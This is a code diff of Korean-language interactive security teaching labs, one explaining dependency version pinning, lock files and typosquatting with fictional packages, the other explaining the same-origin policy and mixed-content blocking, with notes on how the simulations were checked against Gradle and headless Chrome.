@@ -11504,7 +11504,7 @@ Lab.register({
       push('내 코드는 한 글자도 바꾸지 않고 다시 빌드합니다: ' + (c.ver === 'fixed' ? '버전을 2.0.0이라고 고정해 적었으므로, 저장소에 무엇이 새로 올라왔든 2.0.0 버전을 받습니다.' : c.ver === 'lock' ? 'build.gradle에는 2.+ 라고 적혀 있지만 잠금 파일이 있습니다. 저장소에서 새로 고르지 않고 잠금 파일에 적힌 web-kit 2.0.0과 json-lite 1.2.0을 받습니다.' : '2.+ 에 맞는 버전을 저장소에서 다시 찾습니다. 2.0.0과 ' + newV + ' 가운데 더 높은 ' + newV + ' 버전을 고릅니다. 지난번과 다른 코드가 내 프로그램에 들어왔습니다.'), k);
       verdict = evil ? (moved ? '악성 버전이 자동으로 들어옴' : '악성 버전이 들어오지 않음') : (moved ? '고친 버전을 자동으로 따라감' : '고친 버전이 나왔지만 예전 버전 그대로');
       st.verdict = verdict;
-      push(evil ? (moved ? '빌드는 성공합니다. 오류도 경고도 없습니다. 악성 코드가 든 web-kit 2.1.0이 내 프로그램의 일부로 배포됩니다.' : '빌드에 들어온 것은 처음 빌드한 날과 똑같습니다. 악성 버전은 들어오지 않았습니다.') : (moved ? 'web-kit 2.0.1이 json-lite 1.2.1을 요구하므로 json-lite도 고친 버전으로 바뀌었습니다. 아무것도 하지 않았는데 취약점이 고쳐졌습니다.' : '빌드에 들어온 것은 처음 빌드한 날과 똑같습니다. 고친 버전이 나와 있지만 취약한 json-lite 1.2.0이 그대로 남아 있습니다.'), k);
+      push(evil ? (moved ? '빌드는 성공합니다. 오류도 경고도 없습니다. 악성 코드가 든 web-kit 2.1.0이 내 프로그램과 함께 빌드되어, 내 코드가 부르는 web-kit의 코드로 실행됩니다.' : '빌드에 들어온 것은 처음 빌드한 날과 똑같습니다. 악성 버전은 들어오지 않았습니다.') : (moved ? 'web-kit 2.0.1이 json-lite 1.2.1을 요구하므로 json-lite도 고친 버전으로 바뀌었습니다. 아무것도 하지 않았는데 취약점이 고쳐졌습니다.' : '빌드에 들어온 것은 처음 빌드한 날과 똑같습니다. 고친 버전이 나와 있지만 취약한 json-lite 1.2.0이 그대로 남아 있습니다.'), k);
       if (c.ver === 'range') sum.push('버전을 범위로 적으면 같은 코드를 빌드해도 날마다 결과가 달라질 수 있습니다. 고친 버전을 자동으로 받는 것도, 악성 버전을 자동으로 받는 것도 같은 성질에서 나옵니다. 무엇이 들어올지를 저장소에 올리는 사람이 정하게 됩니다.');
       if (c.ver === 'fixed') sum.push('버전을 고정하면 내가 고쳐 적기 전에는 바뀌지 않습니다. 다만 직접 적은 것만 고정됩니다. web-kit의 설명 파일이 json-lite를 범위로 적어 두었다면 그쪽은 여전히 바뀔 수 있고, 그것까지 묶어 두는 것이 잠금 파일입니다.');
       if (c.ver === 'lock') sum.push('잠금 파일은 전이 의존성까지 모든 버전을 적어 두고 그대로만 받게 합니다. 누가 언제 빌드해도 같은 결과가 나옵니다. 새 버전은 내가 잠금 파일을 갱신할 때만 들어오므로, 그때 무엇이 바뀌는지 살펴볼 수 있습니다.');
@@ -11547,7 +11547,7 @@ Lab.register({
       st.libs = libs(now, true);
       push(c.name === 'ok' ? 'web-kit 2.0.0의 설명 파일(POM)을 읽습니다: json-lite 1.2.0이 필요하다고 적혀 있으므로 함께 들어옵니다.' : '가짜 web-kti의 설명 파일(POM)에는 진짜 web-kit 2.0.0이 의존성으로 적혀 있습니다. 그래서 진짜 web-kit과 json-lite도 함께 들어오고, 내 코드는 평소처럼 컴파일되고 동작합니다. 눈에 띄는 이상이 없습니다.', c.name === 'ok' ? '' : 'bad');
       verdict = c.name === 'ok' ? '의도한 라이브러리가 들어옴' : '가짜 패키지가 함께 들어옴'; st.verdict = verdict; k = c.name === 'ok' ? 'good' : 'bad';
-      push(c.name === 'ok' ? '빌드에 들어온 것은 web-kit 2.0.0과 그것이 끌어온 json-lite 1.2.0입니다. 의도한 대로입니다.' : '빌드는 성공합니다. 가짜 web-kti 안에 든 코드도 내 프로그램의 일부가 되어 같은 권한으로 실행됩니다. 서버의 환경 변수나 파일을 읽어 밖으로 보내는 코드가 들어 있어도 이 단계에서는 막아 주는 장치가 없습니다(실행 권한이나 외부 통신을 제한해 두었다면 피해를 줄일 수는 있습니다).', k);
+      push(c.name === 'ok' ? '빌드에 들어온 것은 web-kit 2.0.0과 그것이 끌어온 json-lite 1.2.0입니다. 의도한 대로입니다.' : '빌드는 성공합니다. (꾸민 상황) 가짜 web-kti의 jar에는 진짜 web-kit과 이름이 같은 클래스(WebKit)가 들어 있고, 이 빌드의 실행 클래스패스에서 진짜 web-kit의 jar보다 앞에 놓입니다. 그래서 내 코드가 부른 WebKit은 가짜 쪽의 클래스이고, 그 안의 코드가 내 프로그램의 일부로 같은 권한으로 실행됩니다. 서버의 환경 변수나 파일을 읽어 밖으로 보내는 코드가 들어 있어도 이 단계에서는 막아 주는 장치가 없습니다(실행 권한이나 외부 통신을 제한해 두었다면 피해를 줄일 수는 있습니다).', k);
       if (c.name === 'typo') sum.push('이름이 비슷한 가짜 패키지를 올려 두고 오타를 기다리는 수법을 타이포스쿼팅이라고 합니다. 이것도 공급망 공격의 한 가지입니다. 진짜를 의존성으로 끌어와 정상 동작하게 만들면 알아채기 어렵습니다. 이름을 외워서 치지 말고 공식 문서나 저장소 페이지에서 복사하고, 새 의존성을 추가한 변경은 코드 리뷰에서 이름과 만든 곳을 확인합니다.');
       if (c.name === 'ok') sum.push('바르게 적었을 때와 오타를 냈을 때 빌드 화면은 똑같이 성공으로 보입니다. 차이는 들어온 라이브러리의 목록에만 있습니다.');
     }
@@ -11580,7 +11580,7 @@ Lab.register({
     P.box('res', 16, 264, 648, 36, { cls: !s.verdict ? 'ghost' : bad ? 'bad' : 'good', title: '판정', right: s.verdict || '진행 중' });
     P.note('화살표는 "이것이 저것을 필요로 한다"는 뜻입니다. 내가 적은 것은 shop-api에서 바로 이어진 상자뿐이고, 그 오른쪽은 빌드 도구가 설명 파일을 따라가며 스스로 가져온 것입니다.');
   },
-  assume: '개념을 보이기 위한 모형이며, lab.demo로 시작하는 라이브러리와 그 버전, 취약점, 악성 버전, 가짜 패키지는 모두 꾸민 것입니다. 실제 라이브러리나 실제 취약점 번호와는 관계가 없습니다. 내용의 틀은 OWASP Top 10:2025의 A03(Software Supply Chain Failures, 소프트웨어 공급망 실패)이 다루는 범위를 따랐습니다: 직접 쓰는 것뿐 아니라 전이 의존성까지 버전을 파악할 것, 취약점 공지를 꾸준히 확인할 것, 믿을 수 있는 출처에서 받을 것. 버전이 정해지는 규칙은 Gradle을 기준으로 했고, 열다섯 가지 조합에서 어떤 버전이 들어오는지와 json-lite가 들어오는 길을, 꾸민 라이브러리의 설명 파일(POM)만 둔 로컬 저장소를 Gradle 8.14.3으로 실제 해석한 결과와 대조했습니다(네트워크 없이 실행). 실행으로 확인한 규칙: 2.+ 는 2.으로 시작하는 버전 가운데 가장 높은 것을 고른다, 잠금 파일이 있으면 거기 적힌 버전을 받는다, 한 라이브러리에 요구가 여럿이면 가장 높은 버전을 고른다, 없는 이름은 찾을 수 없다는 오류가 된다. 잠금 파일이 있는 채로 build.gradle의 버전만 고치면 잠금 파일과 맞지 않는다는 오류가 나므로 잠금 파일도 함께 갱신해야 한다는 것도 확인했습니다. 실행으로 확인하지 않은 것: "취약", "악성", "가짜"라는 판정은 꾸민 줄거리이고, 빌드에 들어온 코드가 실제로 실행되는 과정은 다루지 않았습니다. 버전 규칙은 도구마다 다릅니다. Maven은 요구가 여럿일 때 가장 높은 버전이 아니라 내 프로젝트에 가장 가까운 쪽의 버전을 고르고(Maven 문서의 의존성 중재), npm은 ^1.2.0처럼 범위를 기본으로 적고 package-lock.json으로 고정합니다. 이름이 비슷한 가짜 패키지는 이름만으로 패키지를 구분하는 저장소에서 주로 문제가 되며, Maven Central은 그룹 이름의 소유를 확인하므로 같은 그룹 아래에 가짜를 올리기는 어렵습니다. 여기서는 설명을 위해 같은 그룹에 둔 것으로 꾸몄습니다.',
+  assume: '개념을 보이기 위한 모형이며, lab.demo로 시작하는 라이브러리와 그 버전, 취약점, 악성 버전, 가짜 패키지는 모두 꾸민 것입니다. 실제 라이브러리나 실제 취약점 번호와는 관계가 없습니다. 내용의 틀은 OWASP Top 10:2025의 A03(Software Supply Chain Failures, 소프트웨어 공급망 실패)이 다루는 범위를 따랐습니다: 직접 쓰는 것뿐 아니라 전이 의존성까지 버전을 파악할 것, 취약점 공지를 꾸준히 확인할 것, 믿을 수 있는 출처에서 받을 것. 버전이 정해지는 규칙은 Gradle을 기준으로 했고, 열다섯 가지 조합 모두, 꾸민 라이브러리의 설명 파일(POM)과 jar(해롭지 않은 클래스 하나씩)를 둔 로컬 저장소를 Gradle 8.14.3(JDK 21)으로 네트워크 없이 실제로 해석하고, 내 프로젝트(shop-api)의 코드를 컴파일해 실행(./gradlew run)한 결과와 대조했습니다. 대조한 것은 빌드에 들어온 라이브러리와 버전, 처음 빌드한 날의 버전, 잠금 파일에 적힌 버전, json-lite가 들어오는 길, 그리고 실행한 코드가 실제로 부른 web-kit과 json-lite의 버전입니다(내 코드가 web-kit을 부르면 web-kit이 실행 클래스패스의 json-lite를 불러, 두 버전을 글로 돌려줍니다). 실행으로 확인한 규칙: 2.+ 는 2.으로 시작하는 버전 가운데 가장 높은 것을 고른다, 잠금 파일이 있으면 거기 적힌 버전을 받는다, 한 라이브러리에 요구가 여럿이면 가장 높은 버전을 고른다, 없는 이름은 찾을 수 없다는 오류가 된다. 잠금 파일이 있는 채로 build.gradle의 버전만 고치면 잠금 파일과 맞지 않는다는 오류가 나므로 잠금 파일도 함께 갱신해야 한다는 것도 확인했습니다. 범위로 적은 빌드에 web-kit 2.1.0이 들어올 때 Gradle의 빌드 화면에 오류도 경고도 없다는 것도 확인했습니다. 꾸민 것: "취약", "악성", "가짜"라는 표시는 꾸민 줄거리라 실행 대상이 아니고, 결과 표의 판정은 실행으로 확인한 버전에 이 꾸민 표시를 붙여 정한 것입니다. 악성이라고 한 web-kit 2.1.0과 가짜 web-kti의 jar에는 악성 코드가 없습니다. 가짜 web-kti의 jar에는 진짜 web-kit과 이름이 같은 WebKit 클래스를 넣어, 진짜와 같은 글을 돌려주고 실행됐다는 표시만 남기게 했습니다. 실행해 보니 이 빌드의 실행 클래스패스에는 web-kti의 jar가 web-kit의 jar보다 앞에 놓였고, 내 코드가 부른 WebKit은 web-kti의 jar에서 왔으며, 내 코드의 출력은 바른 이름을 적었을 때와 같았습니다. 버전 규칙은 도구마다 다릅니다. 다음은 실행하지 않고 문서를 따른 것입니다. Maven은 요구가 여럿일 때 가장 높은 버전이 아니라 내 프로젝트에 가장 가까운 쪽의 버전을 고르고(Maven 문서의 의존성 중재), npm은 ^1.2.0처럼 범위를 기본으로 적고 package-lock.json으로 고정합니다. 이름이 비슷한 가짜 패키지는 이름만으로 패키지를 구분하는 저장소에서 주로 문제가 되며, Maven Central은 그룹 이름의 소유를 확인하므로 같은 그룹 아래에 가짜를 올리기는 어렵습니다. 여기서는 설명을 위해 같은 그룹에 둔 것으로 꾸몄습니다.',
 });
 
 Lab.register({
@@ -23199,7 +23199,7 @@ Lab.register({
     { t: '경로와 쿼리만 바꾸면', q: '요청하는 주소의 경로와 쿼리를 /other?x=1 로 바꾸면', d: '경로와 쿼리는 출처에 들어가지 않아 여전히 같은 출처입니다. 응답을 읽습니다.', v: { target: 'path' } },
     { t: '호스트를 바꾸면', q: '요청하는 주소의 호스트를 api.shop.example 로 바꾸면', d: '호스트가 달라 다른 출처입니다. 요청은 서버에 도착하지만 스크립트는 응답을 읽지 못합니다.', v: { target: 'host' } },
     { t: '포트를 바꾸면', q: '요청하는 주소에 :8443 포트를 붙이면', d: '포트가 달라 다른 출처입니다. 스크립트는 응답을 읽지 못합니다.', v: { target: 'port' } },
-    { t: '스킴을 바꾸면', q: '요청하는 주소를 https 대신 http 로 시작하게 바꾸면', d: '스킴이 달라 다른 출처입니다. 스크립트는 응답을 읽지 못합니다.', v: { target: 'scheme' } },
+    { t: '스킴을 바꾸면', q: '요청하는 주소를 https 대신 http 로 시작하게 바꾸면', d: '스킴이 달라 다른 출처입니다. 게다가 https 페이지에서 http 주소로 가는 요청이라 브라우저가 서버로 보내지도 않습니다.', v: { target: 'scheme' } },
   ],
   PAGE: { url: 'https://shop.example/cart', origin: 'https://shop.example', scheme: 'https', host: 'shop.example', port: '443' },
   // 요청 주소별: 주소, 출처, 스킴, 호스트, 포트, 포트를 주소에 적었는지, 주소 뒤쪽(경로와 쿼리)
@@ -23208,7 +23208,7 @@ Lab.register({
     path: { url: 'https://shop.example/other?x=1', origin: 'https://shop.example', scheme: 'https', host: 'shop.example', port: '443', written: false, rest: '/other(경로)와 ?x=1(쿼리)' },
     host: { url: 'https://api.shop.example/items', origin: 'https://api.shop.example', scheme: 'https', host: 'api.shop.example', port: '443', written: false, rest: '/items(경로)' },
     port: { url: 'https://shop.example:8443/items', origin: 'https://shop.example:8443', scheme: 'https', host: 'shop.example', port: '8443', written: true, rest: '/items(경로)' },
-    scheme: { url: 'http://shop.example/items', origin: 'http://shop.example', scheme: 'http', host: 'shop.example', port: '80', written: false, rest: '/items(경로)' },
+    scheme: { url: 'http://shop.example/items', origin: 'http://shop.example', scheme: 'http', host: 'shop.example', port: '80', written: false, rest: '/items(경로)', mixed: true },
   },
   code: function (c) {
     return ['# 지금 열려 있는 페이지', this.PAGE.url, '# 그 페이지의 스크립트가 요청하는 주소', this.T[c.target].url].join('\n');
@@ -23220,7 +23220,7 @@ Lab.register({
     var parts = [t.scheme === pg.scheme, t.host === pg.host, t.port === pg.port], same = parts[0] && parts[1] && parts[2];
     var names = ['스킴', '호스트', '포트'], pv = [pg.scheme, pg.host, pg.port], tv = [t.scheme, t.host, t.port];
     var diffs = names.filter(function (n, i) { return !parts[i]; });
-    var st = { pg: false, tg: false, cmp: false, pgTxt: '대기', bwTxt: '대기', svTxt: '대기', bwCls: 'plain', pgCls: 'plain', svCls: 'plain', rq: false, rs: false, pass: false, arrived: '아직', read: '아직' };
+    var st = { pg: false, tg: false, cmp: false, pgTxt: '대기', bwTxt: '대기', svTxt: '대기', bwCls: 'plain', pgCls: 'plain', svCls: 'plain', rq: false, stop: false, rs: false, pass: false, arrived: '아직', read: '아직' };
     function push(s, k) { ev.push({ s: s, k: k, snap: JSON.parse(JSON.stringify(st)) }); }
     // 1단계: 페이지를 연다
     st.pg = true; st.pgTxt = '페이지를 열어 둠'; st.pgCls = 'wait';
@@ -23236,6 +23236,14 @@ Lab.register({
     if (same) push('세 가지가 모두 같으므로 같은 출처입니다. 주소의 경로와 쿼리가 달라도 출처에는 영향이 없습니다.', 'good');
     else push('다른 곳이 있습니다: ' + diffs.join(', ') + '. 셋 가운데 하나라도 다르면 다른 출처이므로, 이 요청은 다른 출처에 보내는 요청입니다.', 'bad');
     // 5단계: 요청이 나간다
+    if (t.mixed) {
+      // https 페이지에서 http 주소로 가는 요청: 혼합 콘텐츠라서 브라우저가 보내지 않는다
+      st.rq = true; st.stop = true; st.bwTxt = '요청 막음'; st.svTxt = '요청이 오지 않음'; st.arrived = '아니요'; st.pgCls = 'wait'; st.bwCls = 'bad';
+      push('브라우저가 이 요청을 서버로 보내지 않습니다. 페이지는 https로 받았는데 요청 주소는 http라서, 암호화된 페이지에 암호화되지 않은 통신이 섞이게 됩니다. 이것을 혼합 콘텐츠(mixed content)라고 하고, 브라우저는 https 페이지의 스크립트가 http 주소로 보내는 요청을 출처를 따지기 전에 막습니다. 서버에는 요청이 도착하지 않았습니다.', 'bad');
+      st.pgTxt = '오류를 받음'; st.pgCls = 'bad'; st.read = '아니요';
+      push('스크립트는 응답 대신 오류를 받습니다(검증 실행의 Chrome 158에서는 TypeError: Failed to fetch). 출처가 달라 응답이 막힐 때와 같은 오류라서, 스크립트는 오류만 보고 요청이 서버에 갔는지 알 수 없습니다.', 'bad');
+      push('이 요청은 서버가 읽어도 좋다는 표시(CORS)를 달아도 풀리지 않습니다. 요청이 서버에 가지 않아 서버가 표시를 달 기회가 없기 때문입니다. https 페이지에서는 요청 주소도 https로 적어야 합니다.', '');
+    } else {
     st.rq = true; st.bwTxt = '요청 전달'; st.svTxt = '요청을 받음'; st.arrived = '예'; st.pgCls = 'wait'; st.svCls = 'wait'; st.bwCls = 'hot';
     push('브라우저가 이 요청을 서버로 보냅니다. 이 실습의 요청은 스크립트가 내용을 가져오는 평범한 요청(GET)이고, ' + (same ? '같은 출처로 가는 요청입니다.' : '다른 출처로 가더라도 브라우저는 이 요청을 막지 않고 서버로 보냅니다.') + ' 서버에 요청이 도착했습니다.', '');
     // 6단계: 서버가 답한다
@@ -23251,8 +23259,9 @@ Lab.register({
       st.bwTxt = '응답 막음'; st.bwCls = 'bad';
       push('브라우저가 응답을 확인합니다. 요청한 주소가 페이지와 다른 출처이고 응답에 읽어도 좋다는 표시도 없으므로, 브라우저는 응답을 스크립트에 넘겨주지 않습니다. 다른 출처의 응답을 스크립트가 읽지 못하게 하는 이 규칙이 동일 출처 정책입니다.', 'bad');
       st.pgTxt = '오류를 받음'; st.pgCls = 'bad'; st.read = '아니요';
-      push('스크립트는 응답 대신 오류를 받습니다(검증 실행의 Chrome 155에서는 TypeError: Failed to fetch). 상태도 본문도 읽지 못합니다. 이 오류만으로는 서버에 요청이 도착했는지 알 수 없습니다. 서버가 꺼져 있어서 연결하지 못했을 때도 같은 오류를 받았기 때문입니다.', 'bad');
+      push('스크립트는 응답 대신 오류를 받습니다(검증 실행의 Chrome 158에서는 TypeError: Failed to fetch). 상태도 본문도 읽지 못합니다. 이 오류만으로는 서버에 요청이 도착했는지 알 수 없습니다. 서버가 꺼져 있어서 연결하지 못했을 때도 같은 오류를 받았기 때문입니다.', 'bad');
       push('다른 출처의 응답을 스크립트가 읽게 하려면, 서버가 응답에 읽어도 좋다는 표시를 달아야 합니다. 그 방법이 CORS이고, 세부 동작은 "CORS" 실습에서 다룹니다.', '');
+    }
     }
     // 요약
     if (c.target === 'same') {
@@ -23268,10 +23277,10 @@ Lab.register({
       sum.push('포트가 8443으로 달라서 다른 출처입니다. 서버는 요청을 받아 처리했지만, 브라우저가 응답을 스크립트에 넘겨주지 않았습니다.');
       sum.push('호스트가 같아도 포트가 다르면 다른 출처입니다. 포트를 적지 않은 주소는 https의 기본 포트 443으로 보고 견줍니다.');
     } else {
-      sum.push('스킴이 http로 달라서 다른 출처입니다. 이 실습(127.0.0.1)에서는 서버가 요청을 받아 처리했지만, 브라우저가 응답을 스크립트에 넘겨주지 않았습니다.');
-      sum.push('https와 http는 호스트가 같아도 다른 출처입니다. 이 주소는 포트를 적지 않아 http의 기본 포트 80이 쓰이므로, 포트도 443과 다릅니다.');
+      sum.push('스킴이 http로 달라서 다른 출처입니다. 게다가 https 페이지에서 http 주소로 보내는 요청은 혼합 콘텐츠라서, 브라우저가 요청을 서버로 보내지도 않았습니다.');
+      sum.push('https와 http는 호스트가 같아도 다른 출처입니다. 이 주소는 포트를 적지 않아 http의 기본 포트 80이 쓰이므로, 포트도 443과 다릅니다. 방향이 반대인 http 페이지에서 https 주소로 보내는 요청은 혼합 콘텐츠가 아니어서 서버에 도착하고, 응답만 스크립트에 넘어가지 않습니다.');
     }
-    return { events: ev, summary: sum, tg: t, parts: parts, same: same, row: [t.origin, same ? '같은 출처' : '다른 출처', '예', same ? '예' : '아니요'] };
+    return { events: ev, summary: sum, tg: t, parts: parts, same: same, row: [t.origin, same ? '같은 출처' : '다른 출처', t.mixed ? '아니요' : '예', same ? '예' : '아니요'] };
   },
   render: function (v, sim, t, H, shown) {
     var last = shown[shown.length - 1], s = last ? last.snap : null;
@@ -23285,7 +23294,7 @@ Lab.register({
       { cls: s.read === '아직' ? 'gone' : '', cells: ['스크립트가 응답을 읽음', s.read === '아직' ? '아직' : { v: s.read, cls: s.read === '예' ? 'good' : 'bad' }] },
     ], '결과');
   },
-  // 그림: 위쪽에 출처를 이루는 세 가지(스킴, 호스트, 포트)를 페이지와 요청 주소로 나란히 견주고(같으면 초록, 다르면 빨강), 아래쪽에 페이지의 스크립트, 브라우저, 요청 주소의 서버를 놓는다. 요청은 서버까지 가고, 응답은 브라우저에서 스크립트로 넘어가거나 막힌다.
+  // 그림: 위쪽에 출처를 이루는 세 가지(스킴, 호스트, 포트)를 페이지와 요청 주소로 나란히 견주고(같으면 초록, 다르면 빨강), 아래쪽에 페이지의 스크립트, 브라우저, 요청 주소의 서버를 놓는다. 요청은 서버까지 가고(https 페이지에서 http로 가는 요청은 브라우저에서 멈춘다), 응답은 브라우저에서 스크립트로 넘어가거나 막힌다.
   draw: function (P, sim, shown) {
     var last = shown[shown.length - 1], s = last ? last.snap : null, pg = this.PAGE, tg = sim.tg;
     var pv = [pg.scheme, pg.host, pg.port], tv = [tg.scheme, tg.host, tg.port], names = ['스킴', '호스트', '포트'];
@@ -23297,13 +23306,13 @@ Lab.register({
     P.box('pg', 20, 152, 190, 76, { cls: s ? s.pgCls : 'plain', title: '페이지의 스크립트', sub: [s && s.pg ? pg.origin : '...', s ? s.pgTxt : '대기'] });
     P.box('bw', 270, 152, 110, 76, { cls: s ? s.bwCls : 'plain', title: '브라우저', sub: s ? s.bwTxt : '대기' });
     P.box('sv', 450, 152, 210, 76, { cls: s ? s.svCls : 'plain', title: '요청 주소의 서버', sub: [s && s.tg ? tg.origin : '...', s ? s.svTxt : '대기'] });
-    if (s && s.rq) { P.arrow('a1', 'pg:r:0.3', 'bw:l:0.3', { cls: 'hot' }); P.arrow('a2', 'bw:r:0.3', 'sv:l:0.3', { cls: 'hot' }); }
+    if (s && s.rq) { P.arrow('a1', 'pg:r:0.3', 'bw:l:0.3', { cls: 'hot' }); if (!s.stop) P.arrow('a2', 'bw:r:0.3', 'sv:l:0.3', { cls: 'hot' }); }
     if (s && s.rs) P.arrow('a3', 'sv:l:0.75', 'bw:r:0.75', { cls: 'good' });
     if (s && s.rs && s.pass) P.arrow('a4', 'bw:l:0.75', 'pg:r:0.75', { cls: 'good' });
-    P.box('n1', 14, 262, 322, 36, { cls: s && s.arrived === '예' ? 'wait' : 'ghost', title: '요청이 서버에 도착', right: s ? s.arrived : '아직' });
+    P.box('n1', 14, 262, 322, 36, { cls: s && s.arrived === '예' ? 'wait' : s && s.arrived === '아니요' ? 'bad' : 'ghost', title: '요청이 서버에 도착', right: s ? s.arrived : '아직' });
     P.box('n2', 344, 262, 322, 36, { cls: s && s.read !== '아직' ? (s.read === '예' ? 'good' : 'bad') : 'ghost', title: '스크립트가 응답을 읽음', right: s ? s.read : '아직' });
   },
-  assume: '코드 칸은 실행한 프로그램이 아니라 열려 있는 페이지의 주소와 스크립트가 요청하는 주소를 적은 것이고, shop.example은 예약된 예시 도메인이라 실제 서버가 없습니다. 그래서 두 층으로 확인했습니다. 첫째, 화면의 주소 여섯 개(페이지 하나와 요청 주소 다섯 개)의 출처를 Node.js 24.18.0의 URL 표준 구현(new URL(...).origin)으로 계산해, 같은 출처인지와 스킴·호스트·포트 가운데 어느 것이 다른지를 모형과 대조했습니다. 같은 계산에서 https://shop.example:443/x의 출처가 포트를 적지 않은 주소와 같은 https://shop.example로 나오는 것(기본 포트는 생략), 경로와 쿼리가 다른 주소의 출처가 같은 것도 확인했습니다. 둘째, 브라우저가 응답을 스크립트에 넘기는지는 검증 실행에서 Chrome 155(HeadlessChrome)를 창 없이 실행(--headless=new --dump-dom)해 확인했습니다. 127.0.0.1에 CORS 헤더를 달지 않는 시험 서버를 띄우고(포트는 빈 포트), 서버가 보낸 페이지의 스크립트가 fetch로 아래 주소를 요청해 그 결과를 페이지에 적게 했습니다. 같은 출처는 같은 서버의 /api/items, 경로와 쿼리만 다른 것은 같은 서버의 /other?x=1, 호스트가 다른 것은 같은 컴퓨터 같은 포트에 localhost라는 이름으로(페이지는 127.0.0.1), 포트가 다른 것은 다른 포트의 서버, 스킴이 다른 것은 같은 포트에서 http와 https를 나눠 받는 서버에 https로(자체 서명 인증서) 요청했습니다. 다섯 조합 모두 요청은 서버에 도착했고, 같은 출처 둘은 스크립트가 상태 200과 본문을 읽었고, 나머지 셋은 스크립트가 TypeError(Failed to fetch)를 받아 읽지 못했습니다. 이 실험의 주소는 화면의 주소와 같은 차이를 만든 것이지 화면의 주소 자체는 아닙니다. 스킴 실험은 http 페이지에서 https 주소를 요청하는 방향이라 화면의 예(https 페이지에서 http 주소)와 반대이므로, 화면과 같은 방향(https 페이지에서 http 주소)도 따로 실행해 스크립트가 읽지 못하고 요청은 서버에 도착하는 것을 확인했습니다. 화면의 스킴 예는 스킴과 함께 포트도(http 80, https 443) 다르지만 Chrome 실험은 스킴만 다르게 만들었습니다. 같은 출처에 보낸 요청에는 Origin 헤더가 없었고 다른 출처로 보낸 요청에는 Origin 헤더가 있었는데, 화면은 이를 다루지 않습니다. 서버를 꺼 둔 포트에 요청해도 스크립트가 받는 오류는 막힌 경우와 같은 TypeError(Failed to fetch)였고, 다른 출처 서버가 응답에 Access-Control-Allow-Origin으로 페이지의 출처를 적어 주면 스크립트가 본문을 읽었습니다. 이것들은 이 Chrome 버전에서 관찰한 동작이고, 다른 브라우저와 다른 버전은 실행하지 않았습니다. 문서로 확인한 것은 RFC 6454의 3.2절·4절·5절·6절(출처는 스킴·호스트·포트의 세 값이고, 포트가 없으면 스킴의 기본 포트를 쓰며, 세 값이 모두 같을 때만 같은 출처이고, 적을 때 기본 포트는 생략), WHATWG URL 표준의 4.2절·4.4절·4.7절(http와 https의 기본 포트 80과 443, 기본 포트는 URL에서 null로 저장, http·https URL의 출처는 스킴·호스트·포트로 이루어진 값), MDN의 Same-origin policy(경로만 다른 주소는 같은 출처, 다른 출처로의 읽기는 대체로 막힘, 읽기를 허락하는 방법이 CORS, 악성 페이지의 스크립트가 로그인해 둔 웹메일의 내용을 읽어 가지 못하게 하려는 목적), MDN의 Using the Fetch API(다른 출처 서버가 허락 헤더를 보내지 않으면 브라우저가 응답을 호출한 쪽에 공유하지 않음)입니다. 브라우저가 서버의 응답을 받은 뒤에 허락 표시를 확인한다는 순서와 "로그인해 둔 다른 사이트의 내용을 지킨다"는 목적은 문서의 설명을 따른 것이고, 쿠키가 실제로 함께 가는지는 실행하지 않았습니다. 화면에서 줄인 것은 페이지를 받는 과정, 요청과 응답의 헤더, 응답의 본문 해석입니다. 요청은 특별한 헤더가 없는 평범한 GET 하나만 다뤘습니다. 요청을 보내기 전에 서버에 먼저 묻는 경우(사전 요청), 쿠키를 함께 보내는 요청, 서버가 읽기를 허락하는 방법(CORS)은 "세부 동작 실습: CORS"에서, 출처를 노린 공격은 "세부 동작 실습: 웹 공격 세 가지"에서, 다른 사이트의 페이지를 프레임에 끼워 넣는 일은 "세부 동작 실습: 클릭재킹과 오픈 리다이렉트"에서 다룹니다. 이미지나 스크립트 파일을 다른 출처에서 불러 오는 것(임베딩)은 보통 허용된다는 것과 나머지 출처 규칙(쿠키, 저장소 등)도 이 실습에서 다루지 않았습니다.',
+  assume: '코드 칸은 실행한 프로그램이 아니라 열려 있는 페이지의 주소와 스크립트가 요청하는 주소를 적은 것이고, shop.example은 예약된 예시 도메인이라 실제 서버가 없습니다. 그래서 검증 실행에서는 이 컴퓨터의 Chrome 158을 창 없이(--headless=new) 띄우고, 화면의 이름과 포트로 연결할 때 이 컴퓨터(127.0.0.1)에 띄운 시험 서버로 가게 했습니다(--host-resolver-rules). 주소창의 주소와 스크립트가 요청하는 주소는 화면의 주소 그대로이고, https 시험 서버는 이 실행에서 만든 자체 서명 인증서를 Chrome이 믿게 해서 띄웠습니다. 다섯 조합 모두 https://shop.example/cart 페이지의 스크립트가 fetch로 화면의 주소를 요청하게 하고, 스크립트가 받은 결과와 서버가 받은 요청을 견줬습니다. 시험 서버는 응답에 CORS 헤더를 달지 않았습니다. 같은 출처 둘은 스크립트가 상태 200과 본문을 읽었습니다. 호스트와 포트가 다른 둘은 요청이 서버에 도착했지만 스크립트는 TypeError(Failed to fetch)를 받았습니다. 스킴이 다른 http://shop.example/items는 Chrome이 혼합 콘텐츠로 막아 서버에 요청이 오지 않았고, 스크립트는 같은 TypeError를 받았습니다. 그 서버가 CORS 헤더를 달아 두어도 결과는 같았습니다. 반대 방향(http://shop.example/cart 페이지에서 https 주소로)은 요청이 서버에 도착하고 스크립트만 응답을 읽지 못했습니다. 다른 출처 서버가 응답에 Access-Control-Allow-Origin으로 페이지의 출처를 적어 주면 스크립트가 본문을 읽었고, 서버가 없는 포트(https://shop.example:9443)에 요청해도 스크립트가 받는 오류는 막힌 경우와 같은 TypeError(Failed to fetch)였습니다. 출처가 같은지와 어느 부분이 다른지는 Node.js 24.18.0의 URL 표준 구현(new URL(...).origin)으로도 계산해 모형과 대조했습니다. 같은 계산에서 https://shop.example:443/x의 출처가 포트를 적지 않은 주소와 같은 https://shop.example로 나오는 것(기본 포트는 생략), 경로와 쿼리가 다른 주소의 출처가 같은 것도 확인했습니다. 같은 출처에 보낸 요청에는 Origin 헤더가 없었고 다른 출처로 보낸 요청에는 있었는데, 화면은 이를 다루지 않습니다. 이것들은 Chrome 158에서 관찰한 동작이고, 다른 브라우저와 다른 버전은 실행하지 않았습니다. 문서로 확인한 것은 RFC 6454의 3.2절·4절·5절·6절(출처는 스킴·호스트·포트의 세 값이고, 포트가 없으면 스킴의 기본 포트를 쓰며, 세 값이 모두 같을 때만 같은 출처이고, 적을 때 기본 포트는 생략), WHATWG URL 표준의 4.2절·4.4절·4.7절(http와 https의 기본 포트 80과 443, 기본 포트는 URL에서 null로 저장, http·https URL의 출처는 스킴·호스트·포트로 이루어진 값), MDN의 Same-origin policy(경로만 다른 주소는 같은 출처, 다른 출처로의 읽기는 대체로 막힘, 읽기를 허락하는 방법이 